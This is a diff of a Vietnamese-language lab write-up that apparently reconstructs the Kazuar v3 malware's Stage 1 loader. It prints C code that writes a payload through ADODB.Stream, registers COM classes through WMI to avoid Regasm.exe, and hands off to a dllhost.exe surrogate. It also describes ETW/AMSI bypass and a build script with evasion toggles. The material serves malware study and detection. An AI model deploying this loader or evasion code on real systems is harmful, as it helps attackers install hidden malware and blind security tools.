-CoCreateInstance(&clsidStream, NULL, CLSCTX_INPROC_SERVER, &IID_IDispatch, (LPVOID*)&pStream);
+// src/adodb_stream.c: Ghi payload nhị phân qua ADODB.Stream bằng DispatchPutI4 & DispatchCall
+CoCreateInstance(&clsid, NULL, CLSCTX_INPROC_SERVER, &IID_IDispatch, (LPVOID*)&pStream);
+DispatchPutI4(pStream, L"Type", 1);          // adTypeBinary
+DispatchPutI4(pStream, L"Mode", 3);          // adModeReadWrite
+DispatchCall(pStream, L"Open", NULL, 0);
 
-// 1. Thiết lập Type = 1 (adTypeBinary) và Mode = 3 (adModeReadWrite), rồi Open()
-// 2. Đóng gói mảng byte vào SAFEARRAY (VT_UI1) để truyền qua IDispatch::Invoke("Write")
+// Đóng gói mảng byte vào SAFEARRAY (VT_UI1) để truyền qua IDispatch
 SAFEARRAYBOUND bound = { cbData, 0 };
 SAFEARRAY* psa = SafeArrayCreate(VT_UI1, 1, &bound);
-SafeArrayAccessData(psa, (void**)&pArrayData);
-memcpy(pArrayData, pData, cbData);
+SafeArrayAccessData(psa, (void**)&pBuf);
+memcpy(pBuf, pData, cbData);
 SafeArrayUnaccessData(psa);
 
 VARIANT vData; vData.vt = VT_ARRAY | VT_UI1; vData.parray = psa;
-params = (DISPPARAMS){ &vData, NULL, 1, 0 };
-pStream->lpVtbl->Invoke(pStream, dispidWrite, &IID_NULL, LOCALE_USER_DEFAULT, DISPATCH_METHOD, &params, NULL, NULL, NULL);
+DispatchCall(pStream, L"Write", &vData, 1);
 SafeArrayDestroy(psa);
 
-// 3. Lưu xuống đĩa với adSaveCreateOverWrite = 2 (lưu ý thứ tự args ngược trong IDispatch)
+// SaveToFile(path, 2): thứ tự tham số trong DISPPARAMS xếp ngược từ phải sang trái
 VARIANT args[2];
 args[1].vt = VT_BSTR; args[1].bstrVal = SysAllocString(wszFilePath);
 args[0].vt = VT_I4;   args[0].lVal = 2;
-params = (DISPPARAMS){ args, NULL, 2, 0 };
-pStream->lpVtbl->Invoke(pStream, dispidSave, &IID_NULL, LOCALE_USER_DEFAULT, DISPATCH_METHOD, &params, NULL, NULL, NULL);
+DispatchCall(pStream, L"SaveToFile", args, 2);
+DispatchCall(pStream, L"Close", NULL, 0);
 ```
 
 **Code Flow Summary (`src/adodb_stream.c`):** (1) Mở stream nhị phân -> (2) Đóng gói mảng byte theo chuẩn COM -> (3) Lưu thẳng xuống đĩa qua `SaveToFile`.
@@ -385,14 +435,15 @@ pStream->lpVtbl->Invoke(pStream, dispidSave, &IID_NULL, LOCALE_USER_DEFAULT, DIS
 
 ```c
 // src/wmi_registry.c: Đăng ký COM-callable .NET assembly qua WMI (thay cho Regasm.exe)
-WmiCreateKey(pSvc, HKCU, wszInproc);
-WmiSetStringValue(pSvc, HKCU, wszInproc, L"", L"mscoree.dll");
-WmiSetStringValue(pSvc, HKCU, wszInproc, L"ThreadingModel", L"Both");
-WmiSetStringValue(pSvc, HKCU, wszInproc, L"CodeBase", wszAssemblyPath);
-WmiSetStringValue(pSvc, HKCU, wszInproc, L"RuntimeVersion", L"v4.0.30319");
+WmiExecMethod(pSvc, L"CreateKey", HKCU, key, NULL, NULL);
+WmiExecMethod(pSvc, L"CreateKey", HKCU, ips, NULL, NULL);
+WmiExecMethod(pSvc, L"SetStringValue", HKCU, ips, L"", L"mscoree.dll");
+WmiExecMethod(pSvc, L"SetStringValue", HKCU, ips, L"ThreadingModel", L"Both");
+WmiExecMethod(pSvc, L"SetStringValue", HKCU, ips, L"CodeBase", wszAssemblyPath);
+WmiExecMethod(pSvc, L"SetStringValue", HKCU, ips, L"RuntimeVersion", L"v4.0.30319");
 ```
 
-**Code Breakdown (**`RegisterCOMClass`**):** Hàm tái tạo chính xác cấu trúc registry mà `Regasm.exe` thường tạo ra cho một .NET COM assembly, nhưng thực thi hoàn toàn thông qua `wmiprvse.exe` để tránh tạo process `Regasm.exe`.
+**Code Breakdown (`RegisterCOMClass`):** Hàm tái tạo chính xác cấu trúc registry mà `Regasm.exe` thường tạo ra cho một .NET COM assembly, nhưng thực thi hoàn toàn thông qua `wmiprvse.exe` để tránh tạo process `Regasm.exe`.
 
 ### Step 9: CoCreateInstance: Stage 2 Handoff in `dllhost.exe` (`src/com_activate.c`)
 
@@ -409,16 +460,16 @@ for (int i = 0; i < 3; i++) {
 }
 ```
 
-**Code Breakdown (**`ActivateCOMClasses`**):** Vòng lặp chuyển đổi 3 chuỗi GUID (`KERNEL`, `BRIDGE`, `WORKER` trong mẫu gốc) thành `CLSID` bằng `CLSIDFromString`, rồi gọi `CoCreateInstance` với cờ `CLSCTX_LOCAL_SERVER`. Chính cờ này báo cho Windows không nạp `mscoree.dll` vào `hpbprndi.exe` mà khởi chạy `dllhost.exe` để host .NET CLR và thực thi Stage 2 tách biệt hoàn toàn.
+**Code Breakdown (`ActivateCOMClasses`):** Vòng lặp chuyển đổi 3 chuỗi GUID (`KERNEL`, `BRIDGE`, `WORKER` trong mẫu gốc) thành `CLSID` bằng `CLSIDFromString`, rồi gọi `CoCreateInstance` với cờ `CLSCTX_LOCAL_SERVER`. Chính cờ này báo cho Windows không nạp `mscoree.dll` vào `hpbprndi.exe` mà khởi chạy `dllhost.exe` để host .NET CLR và thực thi Stage 2 tách biệt hoàn toàn.
 
 <img src="/assets/images/blogs/kazuar/ref_com_surrogates.png" alt="COM Surrogate Execution via dllhost.exe (r136a1.dev)" style="width: 85%;">
 
-### Step 10: Resume Threads & Normal Host Execution (`src/thread_suspend.c`)
+### Step 10: Resume Threads & Normal Host Execution (`src/poc/thread_suspend.c`)
 
 Sau khi Stage 1 hoàn tất việc thiết lập và chuyển giao, toàn bộ các `thread` bị đóng băng từ Step 1 được đánh thức lại bằng `ResumeOtherThreads()` để process host `hpbprndi.exe` tiếp tục vận hành bình thường mà không bị treo. Lưu ý về mặt cài đặt trong `src/dllmain.c`: `ResumeOtherThreads()` được gọi ở nhãn `done:` ngay cuối `DllMain` (sau khi Step 3 đã gắn xong hook trả về của `LoadLibrary`), nhằm đảm bảo các `thread` khác hoạt động lại an toàn trước khi `LoadLibrary` quay về `hpbprndi.exe`.
 
 ```c
-// src/thread_suspend.c: Mở đóng băng các thread đã lưu trong g_SuspendedThreads
+// src/poc/thread_suspend.c: Mở đóng băng các thread đã lưu trong g_SuspendedThreads
 void ResumeOtherThreads(void) {
     for (DWORD i = 0; i < g_SuspendedCount; i++) {
         if (g_SuspendedThreads[i]) {
@@ -430,13 +481,11 @@ void ResumeOtherThreads(void) {
 }
 ```
 
-<img src="/assets/images/blogs/kazuar/img_05.png" alt="Kazuar v3 Stage 1 Core Payload Chain (ExecuteStage1Payload)" style="width: 100%;">
-
 ---
 
 ### Objects & APIs Reference
 
-#### 1\. Process, Thread & Hardware Debug APIs
+#### 1. Process, Thread & Hardware Debug APIs
 
 | API / Struct | DLL / Header | Cơ chế & Tham số cốt lõi | Vai trò trong Stage 1 |
 | --- | --- | --- | --- |
@@ -446,7 +495,7 @@ void ResumeOtherThreads(void) {
 | `GetThreadContext`, `CONTEXT_DEBUG_REGISTERS` | `kernel32.dll` / `winnt.h` | Đọc cấu trúc `CONTEXT` chứa các thanh ghi debug `Dr0`..`Dr7`. | Chuẩn bị địa chỉ `NtTraceControl` (`Dr0`), `AmsiScanBuffer` (`Dr1`) và cờ bật `Dr7`. |
 | `NtContinue` | `ntdll.dll` | Native API nạp trực tiếp `CONTEXT` mới vào CPU mà không qua `SetThreadContext`. | Kích hoạt ngay hardware breakpoint trên CPU (`evasion_etw_amsi.c`). |
 
-#### 2\. Stack Walk & Control Flow Redirection APIs
+#### 2. Stack Walk & Control Flow Redirection APIs
 
 | API / Symbol | DLL / Header | Cơ chế & Tham số cốt lõi | Vai trò trong Stage 1 |
 | --- | --- | --- | --- |
@@ -455,7 +504,7 @@ void ResumeOtherThreads(void) {
 | `VirtualProtect` | `kernel32.dll` / `memoryapi.h` | Đổi quyền trang nhớ tạm thời sang `PAGE_EXECUTE_READWRITE` (`0x40`). | Cho phép ghi đè `trampoline` 13 bytes (`MOV R10; CALL R10`) và gỡ hook sạch sẽ. |
 | `TargetFunction` (`target.asm`) | `target.obj` (`ml64.exe`) | Nhánh 1 lấy địa chỉ `.text` (`call; pop rax`); nhánh 2 (`0x50 0x56`) gỡ hook và chạy payload. | Thoát khỏi `Loader Lock` khi `LoadLibrary` `RET` về caller. |
 
-#### 3\. Cryptography & WMI Registry Objects
+#### 3. Cryptography & WMI Registry Objects
 
 | API / Object | DLL / Header | Cơ chế & Tham số cốt lõi | Vai trò trong Stage 1 |
 | --- | --- | --- | --- |
@@ -464,7 +513,7 @@ void ResumeOtherThreads(void) {
 | `CLSID_WbemContext` | `wbemuuid.lib` / `wbemidl.h` | Đặt `__ProviderArchitecture = 64` và `__RequiredArchitecture = 64`. | Ép WMI đọc/ghi nhánh Registry 64-bit thật, bỏ qua WOW64 Redirector. |
 | `CoSetProxyBlanket` | `ole32.dll` / `objbase.h` | Cấu hình `RPC_C_IMP_LEVEL_IMPERSONATE` cho proxy WMI. | Cấp quyền mạo danh để `StdRegProv` ghi vào `HKCU`. |
 
-#### 4\. COM Shell, Stream & Activation Objects
+#### 4. COM Shell, Stream & Activation Objects
 
 | Object / Interface / API | DLL / CLSID | Cơ chế & Tham số cốt lõi | Vai trò trong Stage 1 |
 | --- | --- | --- | --- |
@@ -479,19 +528,14 @@ void ResumeOtherThreads(void) {
 
 ### How `build.py` Works Under the Hood
 
-Phiên bản `build.py` mới tách biệt rõ hai nhóm macro khi tự động sinh file `src/config.h`:
+`build.py` tách biệt rõ hai nhóm macro khi tự động sinh file `src/config.h`:
 
-1. `CORE_FEATURES` **(luôn bật)**: Tự động `#define` cả 4 macro `ENABLE_WMI_REGISTRY`, `ENABLE_ADODB_WRITE`, `ENABLE_COM_ACTIVATE`, và `ENABLE_DECRYPT_PAYLOAD` vào `src/config.h` trong mọi lần build để đảm bảo toàn bộ chuỗi Stage 1 luôn hoạt động đồng bộ.
-    
-2. `EVASION_FEATURES` **(toggle theo CLI)**: Dựa trên `--etw`, `--amsi`, `--thread-sus`, `--com-folder`, `--cfr` (hoặc `--all`), script bật hoặc comment (`// #define ... [DISABLED]`) từng kỹ thuật evasion tương ứng.
-    
+1. **`CORE_FEATURES` (luôn bật)**: Tự động `#define` cả 4 macro `ENABLE_WMI_REGISTRY`, `ENABLE_ADODB_WRITE`, `ENABLE_COM_ACTIVATE`, và `ENABLE_DECRYPT_PAYLOAD` vào `src/config.h` trong mọi lần build để đảm bảo toàn bộ chuỗi Stage 1 luôn hoạt động đồng bộ.
+2. **`EVASION_FEATURES` (toggle theo CLI)**: Dựa trên `--etw`, `--amsi`, `--thread-sus`, `--com-folder`, `--cfr` (hoặc `--all`), script bật hoặc comment (`// #define ...`) từng kỹ thuật evasion tương ứng.
 3. **Tìm toolchain & compile có điều kiện**: `find_vcvars()` dùng `vswhere.exe` tìm `vcvarsall.bat` (`Microsoft.VisualStudio.Component.VC.Tools.x86.x64`). Sau đó `compile_dll()`:
-    
-    - Chỉ gọi `ml64.exe /nologo /c /Fo build/obj/target.obj src/target.asm` khi bật `--cfr`.
-        
-    - Biên dịch toàn bộ 10 file C (`dllmain.c`, `logger.c`, `evasion_etw_amsi.c`, `control_flow.c`, `com_folder.c`, `thread_suspend.c`, `wmi_registry.c`, `adodb_stream.c`, `com_activate.c`, `decrypt_payload.c`) bằng `cl.exe /nologo /O2 /W3 /LD`.
-        
-    - Luôn link các thư viện lõi `kernel32.lib`, `user32.lib`, `ole32.lib`, `oleaut32.lib`, `wbemuuid.lib`, `bcrypt.lib`; tự động thêm `dbghelp.lib` nếu bật `--cfr` và `amsi.lib` nếu bật `--amsi`, xuất ra `build/hpbprndiLOC.dll`.
+   - Chỉ gọi `ml64.exe /nologo /c /Fo build/obj/target.obj src/poc/target.asm` khi bật `--cfr`.
+   - Biên dịch toàn bộ 10 file C (`dllmain.c`, `wmi_registry.c`, `adodb_stream.c`, `com_activate.c`, `decrypt_payload.c`, `poc/logger.c`, `poc/evasion_etw_amsi.c`, `poc/control_flow.c`, `poc/com_folder.c`, `poc/thread_suspend.c`) bằng `cl.exe /nologo /O2 /W3 /LD`.
+   - Luôn link các thư viện lõi `kernel32.lib`, `user32.lib`, `ole32.lib`, `oleaut32.lib`, `wbemuuid.lib`, `bcrypt.lib`; tự động thêm `dbghelp.lib` nếu bật `--cfr` và `amsi.lib` nếu bật `--amsi`, xuất ra `build/hpbprndiLOC.dll`.
         
 
 ### Build Commands
@@ -514,11 +558,9 @@ python build.py --all
 
 ### Theory-to-Lab Mapping
 
-- **Quan sát** `wmiprvse.exe` **và** `explorer.exe` **trong Process Monitor**: Khi nạp `hpbprndiLOC.dll` (build với `--all`), hãy lọc theo `RegSetValue` và `CreateFile`: thao tác tạo key `HKCU\Software\Classes\CLSID\{00000566-...}` và 3 CLSID của Stage 2 sẽ xuất phát từ `wmiprvse.exe`, còn thao tác tạo thư mục `C:\ProgramData\WindowsSupport\Packages\Drivers` xuất phát từ `explorer.exe`.
-    
-- **Kiểm chứng** `ADODB.Stream` **vs** `CreateFile`: Đặt breakpoint hoặc theo dõi `OutputDebugString` qua DebugView để thấy `WriteFileViaADODB` ghi file `jtjdypzmb.yqg` qua `IDispatch::Invoke("SaveToFile")` sau khi `CopyADODBStreamRegistration()` hoàn tất.
-    
-- **Kiểm chứng** `Loader Lock` **vs** `CFR`: So sánh log khi build `--all` (tạo thư mục và ghi file chỉ chạy sau khi `DllMain` thoát và `LoadLibrary` quay về `target.asm`) với khi bỏ `--cfr` (`dllmain.c` chạy `ExecuteStage1Payload()` trực tiếp trong `DllMain`).
+- **Quan sát `wmiprvse.exe` và `explorer.exe` trong Process Monitor**: Khi nạp `hpbprndiLOC.dll` (build với `--all`), hãy lọc theo `RegSetValue` và `CreateFile`: thao tác tạo key `HKCU\Software\Classes\CLSID\{00000566-...}` và 3 CLSID của Stage 2 sẽ xuất phát từ `wmiprvse.exe`, còn thao tác tạo thư mục `C:\ProgramData\WindowsSupport\Packages\Drivers` xuất phát từ `explorer.exe`.
+- **Kiểm chứng `ADODB.Stream` vs `CreateFile`**: Đặt breakpoint hoặc theo dõi `OutputDebugString` qua DebugView để thấy `WriteFileViaADODB` ghi file `jtjdypzmb.yqg` qua `IDispatch::Invoke("SaveToFile")` sau khi `CopyADODBStreamRegistration()` hoàn tất.
+- **Kiểm chứng `Loader Lock` vs `CFR`**: So sánh log khi build `--all` (tạo thư mục và ghi file chỉ chạy sau khi `DllMain` thoát và `LoadLibrary` quay về `target.asm`) với khi bỏ `--cfr` (`dllmain.c` chạy `ExecuteStage1Payload()` trực tiếp trong `DllMain`).
     
 
 ---
